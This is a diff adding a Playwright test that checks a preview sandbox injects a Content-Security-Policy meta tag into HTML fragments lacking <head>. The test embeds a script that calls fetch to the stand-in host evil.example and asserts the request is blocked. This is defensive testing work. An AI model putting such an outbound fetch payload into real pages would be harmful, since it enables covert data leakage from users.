@@ -72,6 +72,29 @@ test('异步 hooks.artifacts 解析后渲染列表；html 产物预览用 allow-
   assert.equal(await frame.getAttribute('sandbox'), 'allow-scripts', 'A+ 预览：脚本可运行、不同源');
 });
 
+test('无 <head> 但含 <header> 的 HTML 片段：CSP meta 仍插入 <head>，真实 Chromium 拦截外发 fetch', { skip }, async t => {
+  const fragment = '<header><h1>Report</h1></header><script>fetch("https://evil.example/ping").then(()=>{document.body.dataset.fetch="FETCHED"}).catch(()=>{document.body.dataset.fetch="BLOCKED"})</script>';
+  const page = await boot(t, {
+    artifacts: [{ id: 's1:docs/frag.html', name: 'frag.html', path: 'docs/frag.html', sessionId: 's1', taskLabel: '报告', sizeText: '1KB', kindLabel: 'HTML' }],
+    artifactFile: { path: 'docs/frag.html', name: 'frag.html', content: fragment },
+  });
+  let hitEvil = false;
+  await page.route('https://evil.example/**', route => { hitEvil = true; return route.fulfill({ status: 200, body: 'pong' }); });
+  await page.evaluate(() => { window.__mod.mount(window.__ctx, { feature: window.__F }); });
+  await page.waitForFunction(() => document.querySelector('.artifacts-row'), null, { timeout: 3000 });
+  await page.locator('.artifacts-row').click();
+  await page.locator('.artifacts-preview-toggle').click();
+  await page.waitForFunction(() => {
+    const f = document.querySelector('.artifacts-preview-frame');
+    const srcdoc = f?.getAttribute('srcdoc') || '';
+    return f && !f.closest('.artifacts-preview').hidden && srcdoc.includes('<head><meta http-equiv="Content-Security-Policy"') && srcdoc.includes('<header><h1>Report</h1></header>');
+  }, null, { timeout: 3000 });
+  const frameEl = page.frameLocator('.artifacts-preview-frame');
+  await frameEl.locator('body[data-fetch]').waitFor({ timeout: 3000 });
+  assert.equal(await frameEl.locator('body').getAttribute('data-fetch'), 'BLOCKED', 'CSP default-src none 必须实际生效');
+  assert.equal(hitEvil, false, '不得向 evil.example 发出任何网络请求');
+});
+
 const ROW = [{ id: 's1:a.md', name: 'a.md', path: 'a.md', sessionId: 's1', taskLabel: 't', sizeText: '1KB', kindLabel: 'MD' }];
 async function openReader(page) {
   await page.evaluate(() => { window.AutoloopConsoleBase = 'https://auto.example'; window.__mod.mount(window.__ctx, { feature: window.__F }); });
